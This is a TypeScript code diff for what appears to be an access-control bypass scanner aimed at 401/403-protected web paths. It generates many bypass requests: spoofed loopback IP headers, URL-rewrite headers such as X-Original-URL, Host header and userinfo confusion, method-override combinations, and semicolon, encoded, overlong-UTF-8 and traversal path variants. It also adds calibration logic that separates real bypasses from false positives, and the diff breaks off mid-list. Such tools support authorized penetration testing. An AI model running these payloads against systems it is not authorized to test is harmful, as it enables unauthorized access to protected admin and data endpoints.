@@ -1,5 +1,21 @@
 import * as net from 'net';
 import * as tls from 'tls';
+import {
+    BACKUP_SUFFIXES,
+    COMBO_METHODS,
+    END_PATH_TOKENS,
+    HOST_OVERRIDE_HEADERS,
+    HOST_OVERRIDE_VALUES,
+    IP_SPOOF_HEADERS,
+    LOOPBACK_VALUES,
+    MARKETING_CONTENT_SIGNALS,
+    METHOD_OVERRIDE_HEADERS,
+    METHOD_OVERRIDE_PARAMS,
+    METHOD_OVERRIDE_VALUES,
+    MID_PATH_TOKENS,
+    SENSITIVE_CONTENT_SIGNALS,
+    URL_OVERRIDE_HEADERS,
+} from '../lib/403-payloads.js';
 
 const corsHeaders = {
     'Access-Control-Allow-Origin': '*',
@@ -441,6 +457,7 @@ function looksLikeDefaultPage(text: string): boolean {
 
 function confidenceFor200(response: RawResponse, baseline: BaselineInfo, simTarget: number): Confidence {
     const title = parseTitle(response.body);
+    const text = visibleText(response.body).toLowerCase();
     const improvedFromDenied = baseline.status === 401 || baseline.status === 403;
     const clearlyDifferent = simTarget < 55;
     const titleChanged = title.length > 3 && title !== baseline.title;
@@ -450,6 +467,19 @@ function confidenceFor200(response: RawResponse, baseline: BaselineInfo, simTarg
     // A same-shape page is almost always the same resource rendered slightly
     // differently; never call that a high-confidence bypass.
     if (sameShape) return 'low';
+
+    // Content-aware weighting: a 200 that exposes administrative/data language
+    // is far more likely to be the protected resource than a generic page.
+    const sensitiveHits = SENSITIVE_CONTENT_SIGNALS.filter(signal => text.includes(signal)).length;
+    const marketingHits = MARKETING_CONTENT_SIGNALS.filter(signal => text.includes(signal)).length;
+
+    if (sensitiveHits >= 2 && clearlyDifferent) {
+        return response.body.length >= 600 ? 'high' : 'medium';
+    }
+
+    // A marketing/generic page that happens to differ from the 403 must not
+    // reach high confidence even if its title changed.
+    if (marketingHits >= 2 && sensitiveHits === 0) return 'low';
 
     if (response.body.length > 1200 && titleChanged && clearlyDifferent) return 'high';
     if (response.body.length > 400 && (titleChanged || simTarget < 70)) return 'medium';
@@ -489,45 +519,73 @@ function isCatchAll(candidate: RawResponse, control: RawResponse): boolean {
 /**
  * Build the control request for a technique: same method/headers/request shape,
  * but the protected path replaced by a random path that does not exist.
+ *
+ * `targetPaths` contains every spelling of the protected path that generated
+ * payloads may embed (`/admin?x=1`, `/admin`, `/admin/`). `pathTransform`, when
+ * present, re-applies the technique's own encoding/normalization to the control
+ * path so calibration compares like with like. Without it, an encoded variant
+ * is calibrated against a plain path, which either hides a real bypass (the
+ * encoded control also resolves) or invents one (the encoded control 404s while
+ * a catch-all encoded candidate 200s).
  */
-function buildControlTest(test: TestCase, targetPath: string, controlPath: string): TestCase {
-    const transform = (value: string): string => {
+function buildControlTest(test: TestCase, targetPaths: string[], controlPath: string): TestCase {
+    const aliases = [...new Set(targetPaths.filter(Boolean))].sort((a, b) => b.length - a.length);
+
+    let touchedPath = false;
+    const replaceAliases = (value: string): string => {
         if (!value) return value;
-        if (value === targetPath) return controlPath;
-        if (value.includes(targetPath)) return value.split(targetPath).join(controlPath);
+        for (const alias of aliases) {
+            if (value.includes(alias)) {
+                touchedPath = true;
+                return value.split(alias).join(controlPath);
+            }
+        }
         return value;
     };
 
-    let touchedPath = false;
+    const transformedPath = test.pathTransform ? test.pathTransform(controlPath) : controlPath;
+    const transformedControlPath = transformedPath.startsWith('/') ? transformedPath : `/${transformedPath}`;
+
+    const pathHeaderNames = new Set((test.pathHeaders || []).map(name => name.toLowerCase()));
+
     const headers: Record<string, string> = {};
     for (const [key, value] of Object.entries(test.headers || {})) {
-        const next = transform(value);
-        if (next !== value) touchedPath = true;
-        headers[key] = next;
+        if (pathHeaderNames.has(key.toLowerCase())) {
+            headers[key] = transformedControlPath;
+            touchedPath = true;
+            continue;
+        }
+        headers[key] = replaceAliases(value);
     }
 
     const rawHeaders = (test.rawHeaders || []).map(([key, value]) => {
-        const next = transform(value);
-        if (next !== value) touchedPath = true;
-        return [key, next] as [string, string];
+        if (pathHeaderNames.has(key.toLowerCase())) {
+            touchedPath = true;
+            return [key, transformedControlPath] as [string, string];
+        }
+        return [key, replaceAliases(value)] as [string, string];
     });
 
     let pathOverride = test.pathOverride;
     if (pathOverride !== undefined) {
         if (pathOverride === '*') {
             pathOverride = controlPath;
-        } else if (pathOverride.includes(targetPath)) {
-            pathOverride = pathOverride.split(targetPath).join(controlPath);
-            touchedPath = true;
+        } else if (test.pathTransform) {
+            pathOverride = transformedControlPath;
         } else {
-            pathOverride = controlPath;
+            const substituted = replaceAliases(pathOverride);
+            pathOverride = substituted === pathOverride ? controlPath : substituted;
         }
+        touchedPath = true;
     }
 
     let url = test.url;
     if (!touchedPath) {
         try {
-            url = `${new URL(test.url).origin}${controlPath}`;
+            // Keep the query string shape (e.g. `?_method=GET` or a cache
+            // buster) while replacing only the protected path.
+            const parsed = new URL(test.url);
+            url = `${parsed.origin}${controlPath}${parsed.search}`;
         } catch {
             url = test.url;
         }
@@ -544,6 +602,12 @@ interface TestCase {
     category: string;
     url: string;
     pathOverride?: string;
+    /** Re-applies the technique's path encoding/normalization to a control path. */
+    pathTransform?: (path: string) => string;
+    /** Stable id used for control-probe caching and dedup signatures. */
+    transformId?: string;
+    /** Header names whose value is itself a path and must be rebuilt for controls. */
+    pathHeaders?: string[];
     method: string;
     headers: Record<string, string>;
     rawHeaders?: Array<[string, string]>;
@@ -558,6 +622,9 @@ interface TestCase {
 interface AddOptions {
     url?: string;
     pathOverride?: string;
+    pathTransform?: (path: string) => string;
+    transformId?: string;
+    pathHeaders?: string[];
     method?: string;
     headers?: Record<string, string>;
     rawHeaders?: Array<[string, string]>;
@@ -600,6 +667,8 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
             method,
             url,
             options.pathOverride || '',
+            options.transformId || '',
+            (options.pathHeaders || []).join(',').toLowerCase(),
             JSON.stringify(Object.keys(headers).sort().map(key => [key, headers[key]])),
             JSON.stringify(rawHeaders),
             options.httpVersion || '1.1',
@@ -619,6 +688,9 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
             headers,
             rawHeaders,
             pathOverride: options.pathOverride,
+            pathTransform: options.pathTransform,
+            transformId: options.transformId,
+            pathHeaders: options.pathHeaders,
             httpVersion: options.httpVersion,
             omitHost: options.omitHost,
             chunked: options.chunked,
@@ -628,142 +700,137 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
         });
     };
 
+    // Split a base path into its parent directory, final segment and
+    // query-free form. Path-shape transforms use this so the protected segment
+    // stays in the same position while the surrounding shape changes.
+    const splitBase = (value: string) => {
+        const clean = (value.split('?')[0] || '').replace(/\/+$/, '');
+        const index = clean.lastIndexOf('/');
+        const dir = index >= 0 ? clean.slice(0, index + 1) : '/';
+        const segment = index >= 0 ? clean.slice(index + 1) : clean;
+        return { clean: clean || '/', dir: dir || '/', segment, rel: clean.replace(/^\//, '') };
+    };
+
+    /**
+     * Add a path-shape technique together with its transform, so the control
+     * probe receives the *same* shape applied to a random path.
+     */
+    const addPath = (
+        category: string,
+        technique: (variant: string) => string,
+        transform: (base: string) => string,
+        transformId: string,
+        priority: 1 | 2 | 3 = 2,
+    ) => {
+        const variant = transform(p);
+        // A transform that leaves the protected path unchanged (e.g. upper-case
+        // on an already upper-case path, or dot-encoding a path with no dots)
+        // is the same request as the plain test; skip the duplicate.
+        if (variant === p) return;
+        add(category, technique(variant), {
+            url: origin,
+            pathOverride: withPath(variant),
+            pathTransform: transform,
+            transformId,
+            priority,
+        });
+    };
+
     // ═══════════════════════════════════════════
     // 1. IP / PROXY HEADER SPOOFING
     // ═══════════════════════════════════════════
-    const coreIpHeaders = [
-        'X-Forwarded-For',
-        'X-Real-IP',
-        'X-Client-IP',
-        'X-Remote-IP',
-        'X-Originating-IP',
-        'True-Client-IP',
-        'Cluster-Client-IP',
-        'CF-Connecting-IP',
-        'X-ProxyUser-Ip',
-        'Forwarded',
+    // Curated from PayloadsAllTheThings (Reverse Proxy Misconfigurations) and
+    // the byp4xx/nomore403 header matrices.
+    const coreIpHeaders = IP_SPOOF_HEADERS.filter(header => header !== 'Forwarded');
+    const coreIps = [
+        '127.0.0.1', '127.0.0.2', 'localhost', '0.0.0.0', '::1',
+        '::ffff:127.0.0.1', '::ffff:7f00:1', '[::ffff:127.0.0.1]',
+        '2130706433', '0x7f000001', '10.0.0.1',
     ];
-    const coreIps = ['127.0.0.1', '127.0.0.2', 'localhost', '0.0.0.0', '::1', '2130706433', '0x7f000001', '10.0.0.1'];
 
     for (const header of coreIpHeaders) {
         for (const ip of coreIps) {
-            const value = header === 'Forwarded'
-                ? `for=${ip};proto=https;host=localhost`
-                : ip;
             add('IP Spoofing', `${header}: ${ip}`, {
                 url: baseTarget,
-                headers: { [header]: value },
+                headers: { [header]: ip },
                 priority: ip === '127.0.0.1' ? 1 : 2,
             });
         }
     }
 
-    const extendedIpHeaders = [
-        'X-Forward-For',
-        'X-Forwarded-For-Original',
-        'X-Forwarded-By',
-        'X-Forwarded-For-Ip',
-        'X-Originally-Forwarded-For',
-        'X-True-IP',
-        'X-Real-Ip',
-        'X-Custom-IP-Authorization',
-        'X-Forwarded-Server',
-        'Fastly-Client-IP',
-        'X-Azure-ClientIP',
-        'X-Azure-SocketIP',
-        'X-Sucuri-ClientIP',
-        'X-Envoy-External-Address',
-        'Forwarded-For',
-        'Forwarded-For-Ip',
-        'Client-IP',
-        'X-ProxyUser-IP',
-        'X-Remote-Addr',
-        'X-Original-Remote-Addr',
-    ];
-    for (const header of extendedIpHeaders) {
-        add('IP Spoofing', `${header}: 127.0.0.1`, {
+    // `Forwarded` has its own grammar; send several legal shapes.
+    for (const value of [
+        `for=127.0.0.1`,
+        `for=127.0.0.1;proto=https`,
+        `for=127.0.0.1;proto=https;host=localhost`,
+        `for="[::1]:80";proto=https`,
+        `for=127.0.0.1, for=10.0.0.1`,
+    ]) {
+        add('IP Spoofing', `Forwarded: ${value}`, {
             url: baseTarget,
-            headers: { [header]: '127.0.0.1' },
-            priority: 2,
+            headers: { Forwarded: value },
+            priority: 1,
         });
     }
 
-    const extendedIps = [
-        '127.0.0.1:80',
-        '127.0.0.1:443',
-        '127.0.0.1:0',
-        '127.1',
-        '0177.0000.0000.0001',
-        'http://127.0.0.1',
-        'https://127.0.0.1',
-        '[::1]',
-        '[::1]:80',
-        '[::1]:443',
-        '0177.0.0.1',
-        '0177.1',
-        '0',
-        '*',
-        'null',
-        'norealhost',
-        '10.0.0.0',
-        '192.168.0.1',
-        '192.168.0.2',
-        '192.168.1.0',
-        '192.168.1.1',
-        '172.16.0.1',
-        '172.17.0.1',
-        '8.8.8.8',
-        '127.0.0.1, 127.0.0.1',
-        '127.0.0.1, 8.8.8.8',
-        '8.8.8.8, 127.0.0.1',
-    ];
-    for (const ip of extendedIps) {
+    // Every loopback spelling against the two headers proxies trust most.
+    for (const ip of LOOPBACK_VALUES) {
         add('IP Spoofing', `X-Forwarded-For: ${ip}`, {
             url: baseTarget,
             headers: { 'X-Forwarded-For': ip },
             priority: 2,
         });
     }
+    for (const ip of ['127.0.0.1', '127.0.0.1.', '127.0.0.1,', '::ffff:127.0.0.1', '[::ffff:127.0.0.1]', '0:0:0:0:0:ffff:127.0.0.1']) {
+        add('IP Spoofing', `X-Real-IP: ${ip}`, {
+            url: baseTarget,
+            headers: { 'X-Real-IP': ip },
+            priority: 2,
+        });
+    }
+
+    // Header-order differentials: some proxies trust the first value, some the
+    // last. Covered here as a single comma-joined value and again later as
+    // duplicate header lines.
+    for (const value of [
+        '127.0.0.1, 127.0.0.1',
+        '127.0.0.1, 8.8.8.8',
+        '8.8.8.8, 127.0.0.1',
+        '127.0.0.1,127.0.0.1',
+        'unknown, 127.0.0.1',
+    ]) {
+        add('IP Spoofing', `X-Forwarded-For: ${value}`, {
+            url: baseTarget,
+            headers: { 'X-Forwarded-For': value },
+            priority: 2,
+        });
+    }
+
+    // ═══════════════════════════════════════════
+    // 1b. METHOD + CLIENT-IP COMBINATIONS
+    // ═══════════════════════════════════════════
+    // Many ACLs only check the IP header on GET but trust it on unsafe methods,
+    // or vice versa. Pair the strongest spoof values with each method.
+    for (const method of COMBO_METHODS) {
+        for (const [header, value] of [
+            ['X-Forwarded-For', '127.0.0.1'],
+            ['X-Real-IP', '127.0.0.1'],
+            ['X-Custom-IP-Authorization', '127.0.0.1'],
+        ] as Array<[string, string]>) {
+            add('Multi-Header Combo', `${method} + ${header}: ${value}`, {
+                url: baseTarget,
+                method,
+                headers: { [header]: value },
+                body: ['POST', 'PUT', 'PATCH'].includes(method) ? '' : undefined,
+                priority: 2,
+            });
+        }
+    }
 
     // ═══════════════════════════════════════════
     // 2. URL OVERRIDE / REWRITE HEADERS
     // ═══════════════════════════════════════════
-    const urlHeaders = [
-        'X-Original-URL',
-        'X-Original-URI',
-        'X-Original-Path',
-        'X-Rewrite-URL',
-        'X-Forwarded-Prefix',
-        'X-Forwarded-Path',
-        'X-Forwarded-Uri',
-        'X-Envoy-Original-Path',
-        'X-HTTP-DestinationURL',
-        'X-Request-Uri',
-        'Request-Uri',
-        'Uri',
-        'Url',
-        'Destination',
-        'X-Forwarded',
-        // Additional real-world routing headers used by byp4xx/nomore403.
-        'Base-Url',
-        'Http-Url',
-        'Proxy-Url',
-        'Redirect',
-        'X-Proxy-Url',
-        'X-Forward',
-        'X-Referrer',
-        'Referrer',
-        'X-Arbitrary',
-        'Profile',
-        'X-WAP-Profile',
-        'X-Original-Remote-Addr',
-        'X-Forwarded-For-Original',
-        'X-Originally-Forwarded-For',
-        'X-True-IP',
-        'CF-Connecting_IP',
-        'Real-Ip',
-    ];
-    for (const header of urlHeaders) {
+    for (const header of URL_OVERRIDE_HEADERS) {
         add('URL Override', `${header}: ${cleanPath}`, {
             url: `${origin}/`,
             headers: { [header]: cleanPath },
@@ -776,19 +843,47 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
         });
     }
 
-    for (const value of [
-        cleanPath,
-        `//${cleanPath.replace(/^\//, '')}`,
-        `/%2f${cleanPath.replace(/^\//, '')}`,
-        `/%252f${cleanPath.replace(/^\//, '')}`,
-        cleanPath.toUpperCase(),
-    ]) {
-        add('URL Override', `X-Original-URL: ${value}`, {
-            url: `${origin}/`,
-            headers: { 'X-Original-URL': value },
-            priority: 2,
-        });
+    // Encoded / case / path-shape variants of the value. `pathHeaders` makes the
+    // control probe rebuild the same encoding around a random path instead of
+    // comparing an encoded candidate against a plain control.
+    const overrideValueVariants: Array<{ id: string; label: string; transform: (base: string) => string }> = [
+        { id: 'override-raw', label: 'raw', transform: (base) => base },
+        { id: 'override-double-slash', label: 'double slash', transform: (base) => `//${base.replace(/^\//, '')}` },
+        { id: 'override-enc-slash', label: 'encoded slash', transform: (base) => `/%2f${base.replace(/^\//, '')}` },
+        { id: 'override-double-enc-slash', label: 'double-encoded slash', transform: (base) => `/%252f${base.replace(/^\//, '')}` },
+        { id: 'override-backslash', label: 'backslash', transform: (base) => `/${base.replace(/^\//, '').replace(/\//g, '\\')}` },
+        { id: 'override-uppercase', label: 'uppercase', transform: (base) => base.toUpperCase() },
+        { id: 'override-trailing-dot', label: 'trailing dot', transform: (base) => `${base}.` },
+        { id: 'override-trailing-slash', label: 'trailing slash', transform: (base) => `${base}/` },
+        { id: 'override-semicolon', label: 'semicolon', transform: (base) => `${base};` },
+        { id: 'override-double-enc-dot', label: 'encoded dot', transform: (base) => base.replace(/\./g, '%2e') },
+    ];
+    for (const variant of overrideValueVariants) {
+        const encoded = variant.transform(cleanPath);
+        if (variant.id !== 'override-raw' && encoded === cleanPath) continue;
+        for (const header of ['X-Original-URL', 'X-Rewrite-URL', 'X-Forwarded-Prefix']) {
+            add('URL Override', `${header}: ${variant.label}`, {
+                url: `${origin}/`,
+                headers: { [header]: encoded },
+                pathTransform: variant.transform,
+                transformId: `${variant.id}:${header.toLowerCase()}`,
+                pathHeaders: [header],
+                priority: 2,
+            });
+        }
     }
+
+    // Absolute values in routing headers (some proxies only accept a full URI).
+    add('URL Override', `X-Original-URL: ${origin}${cleanPath}`, {
+        url: `${origin}/`,
+        headers: { 'X-Original-URL': `${origin}${cleanPath}` },
+        priority: 2,
+    });
+    add('URL Override', `X-Rewrite-URL: ${origin}${cleanPath}`, {
+        url: `${origin}/`,
+        headers: { 'X-Rewrite-URL': `${origin}${cleanPath}` },
+        priority: 2,
+    });
 
     add('URL Override', 'X-Original-URL + X-Forwarded-For', {
         url: `${origin}/`,
@@ -801,26 +896,37 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
         priority: 1,
     });
 
+    // Both routing headers at once. Some stacks honour whichever one the
+    // upstream proxy added, so a request that only sets one can still be
+    // rewritten by the other.
+    add('Multi-Header Combo', 'X-Original-URL + X-Rewrite-URL', {
+        url: `${origin}/`,
+        headers: { 'X-Original-URL': cleanPath, 'X-Rewrite-URL': cleanPath },
+        priority: 1,
+    });
+    add('Multi-Header Combo', 'X-Original-URL + X-Rewrite-URL + X-Forwarded-For', {
+        url: `${origin}/`,
+        headers: {
+            'X-Original-URL': cleanPath,
+            'X-Rewrite-URL': cleanPath,
+            'X-Forwarded-For': '127.0.0.1',
+        },
+        priority: 1,
+    });
+    add('Multi-Header Combo', 'X-Original-URL + X-Forwarded-Prefix + X-Forwarded-Host', {
+        url: `${origin}/`,
+        headers: {
+            'X-Original-URL': cleanPath,
+            'X-Forwarded-Prefix': cleanPath,
+            'X-Forwarded-Host': 'localhost',
+        },
+        priority: 2,
+    });
+
     // ═══════════════════════════════════════════
     // 3. HOST OVERRIDE
     // ═══════════════════════════════════════════
-    const hostValues = [
-        'localhost',
-        '127.0.0.1',
-        '127.0.0.1:80',
-        '127.0.0.1:443',
-        'localhost:80',
-        'localhost:443',
-        '[::1]',
-        '[::1]:80',
-        '0.0.0.0',
-        '0',
-        '*',
-        'internal',
-        'admin',
-        targetHost,
-    ];
-    for (const hostValue of hostValues) {
+    for (const hostValue of HOST_OVERRIDE_VALUES) {
         add('Host Override', `Host: ${hostValue}`, {
             url: baseTarget,
             headers: { Host: hostValue },
@@ -828,8 +934,24 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
         });
     }
 
-    for (const header of ['X-Forwarded-Host', 'X-Host', 'X-Forwarded-Server', 'X-HTTP-Host-Override']) {
-        for (const hostValue of ['localhost', '127.0.0.1', '127.0.0.1:80']) {
+    // Userinfo-style authority confusion: some parsers read the host before
+    // `@` and some after, so the ACL and the router disagree about the vhost.
+    for (const hostValue of [
+        `localhost@${targetHost}`,
+        `${targetHost}@localhost`,
+        `127.0.0.1@${targetHost}`,
+        `${targetHost}@127.0.0.1`,
+        `localhost:80@${targetHost}`,
+    ]) {
+        add('Host Override', `Host: ${hostValue}`, {
+            url: baseTarget,
+            headers: { Host: hostValue },
+            priority: 2,
+        });
+    }
+
+    for (const header of HOST_OVERRIDE_HEADERS.filter(name => name.toLowerCase() !== 'host')) {
+        for (const hostValue of ['localhost', '127.0.0.1', '127.0.0.1:80', targetHost]) {
             add('Host Override', `${header}: ${hostValue}`, {
                 url: baseTarget,
                 headers: { [header]: hostValue },
@@ -848,151 +970,127 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
         headers: { Forwarded: 'for=127.0.0.1;proto=https;host=localhost' },
         priority: 1,
     });
+    add('Host Override', 'Host + X-Forwarded-Host both localhost', {
+        url: baseTarget,
+        headers: { Host: 'localhost', 'X-Forwarded-Host': 'localhost' },
+        priority: 1,
+    });
 
     // ═══════════════════════════════════════════
     // 4. PATH MANIPULATION
     // ═══════════════════════════════════════════
     const segments = p.split('/').filter(Boolean);
     const file = segments.length > 0 ? segments[segments.length - 1] : '';
-    const dir = p.slice(0, Math.max(0, p.length - file.length));
 
-    const semicolonPaths = [
-        `/.;${p}`,
-        `/;${p}`,
-        `/;/${p.replace(/^\//, '')}`,
-        `/.;/${p.replace(/^\//, '')}`,
-        `${p}/.;/`,
-        `${p}/..;/`,
-        `${p}/..;/..;/`,
-        `${p};.css`,
-        `${p};.js`,
-        `${p};.html`,
-        `${p};foo=bar`,
-        `${p};jsessionid=none`,
-        `${p};/`,
+    // Every path family below registers a `pathTransform` so the control probe
+    // receives the identical path shape around a random segment. This is what
+    // keeps encoded/case/semicolon variants from calibrating against a plain
+    // path (the root cause of both false positives and false negatives).
+    const suffix = (token: string) => (base: string) => `${splitBase(base).clean}${token}`;
+    const prefix = (piece: string, useRelative = false) => (base: string) =>
+        `${piece}${useRelative ? splitBase(base).rel : splitBase(base).clean}`;
+    const mid = (token: string) => (base: string) => {
+        const { dir: parent, segment } = splitBase(base);
+        return `${parent}${token}/${segment}`;
+    };
+
+    const semicolonTransforms: Array<[string, (base: string) => string, 1 | 2]> = [
+        ['dot-semicolon-prefix', (base) => `/.;${splitBase(base).clean}`, 1],
+        ['semicolon-prefix', (base) => `/;${splitBase(base).clean}`, 1],
+        ['semicolon-slash-prefix', (base) => `/;/${splitBase(base).rel}`, 1],
+        ['semicolon-slash-prefix-dot', (base) => `/.;/${splitBase(base).rel}`, 1],
+        ['semicolon-suffix', suffix('/.;/'), 1],
+        ['dotdot-semicolon-suffix', suffix('/..;/'), 1],
+        ['dotdot-semicolon-double-suffix', suffix('/..;/..;/'), 1],
+        ['css-param', suffix(';.css'), 1],
+        ['js-param', suffix(';.js'), 1],
+        ['html-param', suffix(';.html'), 1],
+        ['foo-param', suffix(';foo=bar'), 1],
+        ['jsessionid-param', suffix(';jsessionid=none'), 1],
+        ['semicolon-slash-suffix', suffix(';/'), 1],
     ];
-    for (const path of semicolonPaths) {
-        add('Semicolon Injection', `Semicolon: ${path}`, {
-            url: origin,
-            pathOverride: withPath(path),
-            priority: 1,
-        });
+    for (const [id, transform, priority] of semicolonTransforms) {
+        addPath('Semicolon Injection', variant => `Semicolon: ${variant}`, transform, `semi:${id}`, priority);
     }
 
-    const corePathVariants = [
-        `${p}/`,
-        `${p}//`,
-        `${p}///`,
-        `${p}/.`,
-        `${p}/./`,
-        `${p}/..`,
-        `${p}/../`,
-        `${p}/%2e/`,
-        `${p}/%2e%2e/`,
-        `${p}/%252e/`,
-        `${p}/%252e%252e/`,
-        `${p}/%ef%bc%8f`,
-        `${p}/%ef%bc%8f..%ef%bc%8f`,
-        `${p}..;/`,
-        `${p};`,
-        `${p};/`,
-        `/${p.replace(/^\//, '')}/..;/`,
-        `${p}%20`,
-        `${p}%09`,
-        `${p}%00`,
-        `${p}%0a`,
-        `${p}%0d`,
-        `${p}%0d%0a`,
-        `${p}%23`,
-        `${p}%3f`,
-        `${p}?`,
-        `${p}#`,
-        `${p}??`,
-        `${p}?x=1`,
-        `//${p.replace(/^\//, '')}`,
-        `${p}//`,
-        `/${p.replace(/^\//, '')}//`,
-        `//;//${p.replace(/^\//, '')}`,
-        `${dir}..%2f${file}`,
-        `${dir}..%252f${file}`,
-        `${dir}../${file}`,
-        `${dir}./${file}`,
-        `/.%2e${p}`,
-        `/%2e${p}`,
-        `/%2e%2e${p}`,
-        `/%252e${p}`,
-        `/%252e%252e${p}`,
-        `${p}.json`,
-        `${p}.html`,
-        `${p}.css`,
-        `${p}.js`,
-        `${p}.xml`,
-        `${p}.txt`,
-        `${p}.php`,
-        `${p}.asp`,
-        `${p}.aspx`,
-        `${p}.jsp`,
-        `${p}/index`,
-        `${p}/index.html`,
-        `${p}/index.php`,
-        `${p}/default.aspx`,
-        `${p}~`,
-        `${p}*`,
-        `${p}::$DATA`,
+    const coreAppendTokens = [
+        '/', '//', '///', '/.', '/./', '/..', '/../', '/%2e/', '/%2e%2e/',
+        '/%252e/', '/%252e%252e/', '/%ef%bc%8f', '/%ef%bc%8f..%ef%bc%8f',
+        '..;/', ';', ';/', '%20', '%09', '%00', '%0a', '%0d', '%0d%0a',
+        '%23', '%3f', '?', '#', '??', '?x=1', '.json', '.html', '.css', '.js',
+        '.xml', '.txt', '.php', '.asp', '.aspx', '.jsp', '~', '*', '::$DATA',
+        '/index', '/index.html', '/index.php', '/default.aspx',
     ];
-    for (const path of [...new Set(corePathVariants)]) {
-        add('Path Manipulation', `Path: ${path}`, {
-            url: origin,
-            pathOverride: withPath(path),
-            priority: 1,
-        });
+    for (const token of coreAppendTokens) {
+        addPath('Path Manipulation', variant => `Path: ${variant}`, suffix(token), `append:${token}`, 1);
     }
 
-    const encodedPathVariants = [
-        p.replace(/\//g, '%2f'),
-        p.replace(/\//g, '%252f'),
-        p.replace(/\//g, '%EF%BC%8F'),
-        p.replace(/\//g, '%ef%bc%8f'),
-        p.replace(/\//g, '%c0%af'),
-        p.replace(/\//g, '%e0%80%af'),
-        p.replace(/\//g, '%u002f'),
-        p.replace(/\//g, '\\'),
-        p.replace(/\//g, '%5c'),
-        `${p}%2e`,
-        `${p}%2e/`,
-        `${p}..\\`,
-        `${p}..%5c`,
-        `${p}.`,
-        `${p}..`,
-        `${p}...`,
-        `${dir}%c0%ae%c0%ae/${file}`,
-        `/./${p.replace(/^\//, '')}`,
-        `/../${p.replace(/^\//, '')}`,
-        `/${p.replace(/^\//, '')}/.`,
-        `/${p.replace(/^\//, '')}/..`,
-        `/${p.replace(/^\//, '')}/%2e%2e`,
-        `/${p.replace(/^\//, '')}//.`,
-        `/${p.replace(/^\//, '')}//..`,
+    const corePrefixTransforms: Array<[string, (base: string) => string]> = [
+        ['double-slash', (base) => `//${splitBase(base).rel}`],
+        ['triple-slash', (base) => `///${splitBase(base).rel}`],
+        ['slash-semicolon-double', (base) => `//;//${splitBase(base).rel}`],
+        ['dot-encoded-dotdot', (base) => `/.%2e${splitBase(base).clean}`],
+        ['encoded-dot', (base) => `/%2e${splitBase(base).clean}`],
+        ['encoded-dotdot', (base) => `/%2e%2e${splitBase(base).clean}`],
+        ['double-encoded-dot', (base) => `/%252e${splitBase(base).clean}`],
+        ['double-encoded-dotdot', (base) => `/%252e%252e${splitBase(base).clean}`],
     ];
-    for (const path of [...new Set(encodedPathVariants)]) {
-        add('Deep Encoding', `Encoded: ${path}`, {
-            url: origin,
-            pathOverride: withPath(path),
-            priority: 2,
-        });
+    for (const [id, transform] of corePrefixTransforms) {
+        addPath('Path Manipulation', variant => `Path: ${variant}`, transform, `core-prefix:${id}`, 1);
     }
 
-    const caseVariants = [
-        `/${p.replace(/^\//, '').split('/').map(part => part.charAt(0).toUpperCase() + part.slice(1)).join('/')}`,
-        `/${p.replace(/^\//, '').toUpperCase()}`,
-        `/${p.replace(/^\//, '').toLowerCase()}`,
+    // Parent-directory rewrites keep the protected segment in place while the
+    // segment before it is replaced by a normalization-confusing token.
+    for (const token of ['..%2f', '..%252f', '../', './']) {
+        addPath('Path Manipulation', variant => `Path: ${variant}`, mid(token), `core-mid:${token}`, 1);
+    }
+
+    const slashEncodings = ['%2f', '%252f', '%EF%BC%8F', '%ef%bc%8f', '%c0%af', '%e0%80%af', '%u002f', '\\', '%5c'];
+    for (const encoding of slashEncodings) {
+        addPath(
+            'Deep Encoding',
+            variant => `Encoded: ${variant}`,
+            (base) => base.replace(/\//g, encoding),
+            `enc-slash:${encoding}`,
+            2,
+        );
+    }
+
+    for (const token of ['%2e', '%2e/', '..\\', '..%5c', '.', '..', '...']) {
+        addPath('Deep Encoding', variant => `Encoded: ${variant}`, suffix(token), `enc-suffix:${token}`, 2);
+    }
+
+    const encodedPrefixTransforms: Array<[string, (base: string) => string]> = [
+        ['dot-slash', (base) => `/./${splitBase(base).rel}`],
+        ['dotdot-slash', (base) => `/../${splitBase(base).rel}`],
+        ['suffix-dot', (base) => `/${splitBase(base).rel}/.`],
+        ['suffix-dotdot', (base) => `/${splitBase(base).rel}/..`],
+        ['suffix-encoded-dotdot', (base) => `/${splitBase(base).rel}/%2e%2e`],
+        ['suffix-double-slash-dot', (base) => `/${splitBase(base).rel}//.`],
+        ['suffix-double-slash-dotdot', (base) => `/${splitBase(base).rel}//..`],
     ];
-    for (const path of caseVariants) {
-        add('Path Manipulation', `Case: ${path}`, {
-            url: origin,
-            pathOverride: withPath(path),
-            priority: 2,
-        });
+    for (const [id, transform] of encodedPrefixTransforms) {
+        addPath('Deep Encoding', variant => `Encoded: ${variant}`, transform, `enc-prefix:${id}`, 2);
+    }
+
+    addPath(
+        'Deep Encoding',
+        variant => `Encoded: ${variant}`,
+        (base) => {
+            const { dir: parent, segment } = splitBase(base);
+            return `${parent}%c0%ae%c0%ae/${segment}`;
+        },
+        'enc-overlong-dotdot',
+        2,
+    );
+
+    const caseTransforms: Array<[string, (base: string) => string]> = [
+        ['title', (base) => `/${splitBase(base).rel.split('/').map(part => part.charAt(0).toUpperCase() + part.slice(1)).join('/')}`],
+        ['upper', (base) => `/${splitBase(base).rel.toUpperCase()}`],
+        ['lower', (base) => `/${splitBase(base).rel.toLowerCase()}`],
+    ];
+    for (const [id, transform] of caseTransforms) {
+        addPath('Path Manipulation', variant => `Case: ${variant}`, transform, `case:${id}`, 2);
     }
 
     // ═══════════════════════════════════════════
@@ -1001,41 +1099,19 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
     // Insert a normalization-confusing segment between the parent directory
     // and the protected segment: /admin -> /..;/admin, /%2e/admin, /;//admin.
     // This is the class of bug that actually bypasses proxy ACLs in the wild.
-    const midPathTokens: Array<[string, 1 | 2]> = [
-        ['..;', 1], ['.;', 1], [';', 1], ['%2e', 1], ['%2e%2e', 1],
-        ['%ef%bc%8f', 1], ['//', 1], ['..;/..;', 1], ['..%2f', 1], ['.%2e', 1],
-        ['..;%2f', 2], ['..%2f..%2f', 2], ['..%5c', 2], ['..%00', 2], ['..%ff', 2],
-        ['%252f', 2], ['%c0%af', 2], ['%e0%80%af', 2], ['%5c', 2], ['%5c..%5c', 2],
